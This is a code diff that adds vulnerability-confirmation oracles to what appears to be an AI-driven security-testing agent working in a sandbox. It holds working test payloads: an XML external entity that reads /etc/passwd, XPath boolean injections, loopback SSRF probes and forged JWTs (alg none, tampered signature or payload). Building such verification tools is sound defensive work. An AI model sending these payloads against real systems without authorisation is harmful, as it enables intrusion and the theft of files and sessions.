@@ -12,6 +12,7 @@ IDOR needs two identities and rejects a login page that returns 200). A miss is 
 
 from __future__ import annotations
 
+import base64
 import json
 import re
 import uuid
@@ -191,7 +192,127 @@ def path_traversal(send: Callable[[str], Resp], repeats: int = REPEATS) -> Oracl
     return OracleResult("not_confirmed", "file_content_outside_the_base_directory", "no traversal payload returned the content of a system file")
 
 
-KINDS = ("reflection", "sql_boolean", "cross_identity_read", "template_injection", "open_redirect", "path_traversal")
+def xxe(send: Callable[[str], Resp], repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`; the value is an XML document. An external entity naming /etc/passwd, against a control whose entity names a file that does not exist. Confirmed when the
+    response holds the first entry of the password file for the real entity and not for the control, every time: the parser read a local file because the document said so.
+    Entity expansion of a plain string is not tested, since a page that echoes the raw document also shows it."""
+    c0 = canary()
+    base = send(f'<?xml version="1.0"?><!DOCTYPE data [<!ENTITY x SYSTEM "file:///etc/{c0}">]><data>&x;</data>')
+    if _PASSWD.search(base.text):
+        return OracleResult("not_confirmed", "file_content_via_xml_entity", "the control (a file that does not exist) already returned password-file content")
+    for _ in range(repeats):
+        for root in ("data", "root"):
+            hit = send(f'<?xml version="1.0"?><!DOCTYPE {root} [<!ENTITY x SYSTEM "file:///etc/passwd">]><{root}>&x;</{root}>')
+            if _PASSWD.search(hit.text):
+                again, ctrl = send(f'<?xml version="1.0"?><!DOCTYPE {root} [<!ENTITY x SYSTEM "file:///etc/passwd">]><{root}>&x;</{root}>'), \
+                              send(f'<?xml version="1.0"?><!DOCTYPE {root} [<!ENTITY x SYSTEM "file:///etc/{canary()}">]><{root}>&x;</{root}>')
+                if _PASSWD.search(again.text) and not _PASSWD.search(ctrl.text):
+                    return OracleResult("confirmed", "file_content_via_xml_entity",
+                                        "an XML document declaring an external entity for /etc/passwd got the file's content back, twice; the same document naming a file "
+                                        "that does not exist did not")
+    return OracleResult("not_confirmed", "file_content_via_xml_entity", "no external-entity document returned the content of a system file")
+
+
+XPATH_ERRORS = re.compile(r"(?:xpath(?:eval)?error|invalid xpath|xpath syntax error|javax\.xml\.xpath|xpathexception|simplexmlelement::xpath|"
+                          r"lxml\.etree\.xpath|unknown xpath|unterminated string in xpath)", re.I)
+
+
+def xpath_injection(send: Callable[[str], Resp], base: str, repeats: int = REPEATS) -> OracleResult:
+    """`send(value)`. The same TRUE/FALSE differential as `sql_boolean`, with XPath conditions (`' or '1'='1`, `' and '1'='2`, and numeric forms), or an XPath error that appears only under
+    attack. Confirmed if the TRUE answer is unlike the FALSE one and the FALSE one is like the baseline (nothing matched), every time."""
+    base_resp = send(base)
+    if XPATH_ERRORS.search(base_resp.text):
+        return OracleResult("not_confirmed", "xpath_boolean_differential", "the baseline itself already shows an XPath error; no clean comparison")
+    for true_v, false_v in ((f"{base}' or '1'='1", f"{base}' and '1'='2"), (f"{base} or 1=1", f"{base} and 1=2")):
+        separated = True
+        for _ in range(repeats):
+            t, f = send(true_v), send(false_v)
+            for r in (t, f):
+                m = XPATH_ERRORS.search(r.text)
+                if m:
+                    return OracleResult("confirmed", "xpath_error_signature", f"an XPath error ({m.group(0)[:60]!r}) appears under the attack value and not in the baseline")
+            if not differs(t, f) or differs(base_resp, f):
+                separated = False
+                break
+        if separated:
+            return OracleResult("confirmed", "xpath_boolean_differential",
+                                f"the TRUE condition ({true_v!r}) answers unlike the FALSE one ({false_v!r}), which answers like the baseline, {repeats}/{repeats} times")
+    return OracleResult("not_confirmed", "xpath_boolean_differential", "no TRUE/FALSE pair separated from each other against the baseline")
+
+
+def _contained(home: str, resp: str) -> float:
+    """Share of the words of `home` that `resp` holds."""
+    th = _tokens(home)
+    return len(th & _tokens(resp)) / len(th) if th else 0.0
+
+
+def ssrf(send: Callable[[str], Resp], home: Resp, ports: list[int], repeats: int = REPEATS) -> OracleResult:
+    """`send(url)`; the value is a URL. `home` is the target's own front page, read directly. A loopback URL on the target's own port (127.0.0.1, localhost, [::1]) is sent, against a control URL on
+    a host that does not resolve. Confirmed when the response holds most of the words of the target's own page for the loopback URL and not for the control, twice: the server fetched a URL the
+    request supplied and returned the body. Only the target itself is asked to fetch, inside the sandbox's isolated network; nothing is aimed at another host."""
+    if not 200 <= home.status < 300 or len(_tokens(home.text)) < 12:
+        return OracleResult("not_confirmed", "server_fetched_its_own_loopback_url", "the target's own page is too small to compare against")
+    for _ in range(repeats):
+        ctrl = send(f"http://{canary()}.example/")
+        if _contained(home.text, ctrl.text) >= 0.5:
+            return OracleResult("not_confirmed", "server_fetched_its_own_loopback_url", "the control URL (a host that does not resolve) also returned the page")
+        for port in ports:
+            for host in ("127.0.0.1", "localhost", "[::1]"):
+                url = f"http://{host}:{port}/"
+                if _contained(home.text, send(url).text) >= 0.6 and _contained(home.text, send(url).text) >= 0.6:
+                    return OracleResult("confirmed", "server_fetched_its_own_loopback_url",
+                                        f"{url} came back with the body of the target's own page, twice, and a URL on a host that does not resolve did not: the server fetches URLs the request supplies")
+    return OracleResult("not_confirmed", "server_fetched_its_own_loopback_url", "no loopback URL came back with the target's own page")
+
+
+def _b64d(s: str) -> bytes:
+    return base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+
+
+def _b64e(b: bytes) -> str:
+    return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+
+def forged_tokens(token: str) -> list[tuple[str, str]]:
+    """(label, token) for three forgeries of a JWT: algorithm none, a damaged signature, and a changed payload under the old signature. [] when `token` is not a three-part JWT."""
+    parts = token.split(".")
+    if len(parts) != 3 or not all(parts[:2]):
+        return []
+    try:
+        header, payload = json.loads(_b64d(parts[0])), json.loads(_b64d(parts[1]))
+    except (ValueError, json.JSONDecodeError):
+        return []
+    none_h = _b64e(json.dumps({**header, "alg": "none"}, separators=(",", ":")).encode())
+    bad_sig = parts[2][:-1] + ("A" if parts[2][-1:] != "A" else "B") if parts[2] else "AAAA"
+    changed = _b64e(json.dumps({**payload, "secai": canary()}, separators=(",", ":")).encode())
+    return [("alg none, no signature", f"{none_h}.{parts[1]}."), ("damaged signature", f"{parts[0]}.{parts[1]}.{bad_sig}"),
+            ("changed payload, old signature", f"{parts[0]}.{changed}.{parts[2]}")]
+
+
+def jwt_signature_not_verified(send: Callable[[str], Resp], token: str, repeats: int = REPEATS) -> OracleResult:
+    """`send(token)` sends one request that carries the token. The real token must be accepted (2xx) and a garbage token must be answered differently (else the endpoint does not check
+    tokens at all). Confirmed when a forged token (algorithm none, a damaged signature, or a changed payload under the old signature) is answered like the real one and unlike the garbage one, every time."""
+    forged = forged_tokens(token)
+    if not forged:
+        return OracleResult("not_confirmed", "jwt_forged_token_accepted", "the value is not a three-part JWT with a JSON header and payload")
+    real, junk = send(token), send("secai.invalid.token")
+    if not 200 <= real.status < 300:
+        return OracleResult("not_confirmed", "jwt_forged_token_accepted", f"the real token was not accepted at this endpoint (status {real.status})")
+    if not differs(real, junk):
+        return OracleResult("not_confirmed", "jwt_forged_token_accepted", "a garbage token is answered like the real one: the endpoint does not depend on the token")
+    for label, tok in forged:
+        ok = True
+        for _ in range(repeats):
+            r = send(tok)
+            if differs(real, r) or not differs(junk, r):
+                ok = False
+                break
+        if ok:
+            return OracleResult("confirmed", "jwt_forged_token_accepted", f"a forged token ({label}) was answered like the real one and unlike a garbage token, {repeats}/{repeats} times")
+    return OracleResult("not_confirmed", "jwt_forged_token_accepted", "none of the three forged tokens was accepted")
+
+
+KINDS = ("reflection", "sql_boolean", "cross_identity_read", "template_injection", "open_redirect", "path_traversal", "xxe", "xpath_injection", "ssrf", "jwt_signature_not_verified")
 
 
 def oracle_tool(http):
@@ -200,12 +321,13 @@ def oracle_tool(http):
     from .agent import Tool, _schema
     from .llm import wrap_artifact
 
-    def call(identity: str, method: str, path: str, params: dict, ids: list[str]) -> Resp:
+    def call(identity: str, method: str, path: str, params: dict, ids: list[str], headers: dict | None = None) -> Resp:
         http._login(identity)
         query, body = (params, None) if method == "GET" else ({}, params)
-        out = http._send(identity, method, path, {}, query, body)
+        headers = headers or {}
+        out = http._send(identity, method, path, headers, query, body)
         status, text = out["status"], out["body"]
-        ids.append(http.record(out, {"identity": identity, "method": method, "path": path, "headers": {}, "query": query, "body": body}))
+        ids.append(http.record(out, {"identity": identity, "method": method, "path": path, "headers": headers, "query": query, "body": body}))
         return Resp(status, text, {str(k).lower(): str(v) for k, v in (out.get("headers") or {}).items()})
 
     def handler(args: dict) -> str:
@@ -225,6 +347,22 @@ def oracle_tool(http):
         elif kind in ("template_injection", "open_redirect", "path_traversal"):
             fn = {"template_injection": template_injection, "open_redirect": open_redirect, "path_traversal": path_traversal}[kind]
             res = fn(lambda v: call(who, method, path, {param: v}, ids))
+        elif kind == "xxe":
+            res = xxe(lambda v: call(who, method, path, {param: v}, ids))
+        elif kind == "xpath_injection":
+            res = xpath_injection(lambda v: call(who, method, path, {param: v}, ids), str(args.get("base_value", "a")))
+        elif kind == "ssrf":
+            ports = [int(args["port"])] if args.get("port") else ([int(http.port)] if getattr(http, "port", None) else [])
+            if not ports:
+                raise ValueError("ssrf needs port (the port the target app listens on, from its manifest)")
+            home = call(who, "GET", str(args.get("home_path", "/")), {}, ids)
+            res = ssrf(lambda v: call(who, method, path, {param: v}, ids), home, ports)
+        elif kind == "jwt_signature_not_verified":
+            token = str(args.get("token", ""))
+            if not token:
+                raise ValueError("jwt_signature_not_verified needs token (a JWT you got from a login response) and path (an endpoint that needs it)")
+            header, scheme = str(args.get("header", "Authorization")), str(args.get("scheme", "Bearer"))
+            res = jwt_signature_not_verified(lambda t: call(who, method, path, {}, ids, {header: f"{scheme} {t}".strip()}), token)
         elif kind == "cross_identity_read":
             ctrl = str(args.get("control_path", ""))
             if not other or not ctrl:
@@ -241,8 +379,12 @@ def oracle_tool(http):
                 "Ask CODE to confirm a hypothesis with a payload-and-control test it sends itself (each request is budgeted and gets an id to cite). "
                 "kind: reflection (param is reflected unescaped), sql_boolean (param is injectable: TRUE/FALSE differential against base_value), "
                 "cross_identity_read (identity owns the object at path, other_identity can read it too; control_path = same route, id that does not exist). "
-                "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 20 requests.",
+                "xxe (param takes an XML document and a parser resolves external entities: /etc/passwd content comes back), xpath_injection (like sql_boolean, XPath conditions), "
+                "ssrf (param takes a URL the server fetches: needs port, the target's own port; home_path = its front page), jwt_signature_not_verified (token = a JWT from a login response, "
+                "path = an endpoint that needs it, header/scheme if not Authorization: Bearer). "
+                "A confirmed result makes a finding that cites its request_ids `exploited`; not_confirmed is not proof of safety. Costs 4 to 25 requests.",
                 _schema(kind={"type": "string", "enum": list(KINDS)}, path={"type": "string"}, param={"type": "string", "optional": True},
                         method={"type": "string", "enum": ["GET", "POST"], "optional": True}, base_value={"type": "string", "optional": True},
                         identity={"type": "string", "optional": True}, other_identity={"type": "string", "optional": True},
-                        control_path={"type": "string", "optional": True}), handler)
+                        control_path={"type": "string", "optional": True}, port={"type": "string", "optional": True}, home_path={"type": "string", "optional": True},
+                        token={"type": "string", "optional": True}, header={"type": "string", "optional": True}, scheme={"type": "string", "optional": True}), handler)
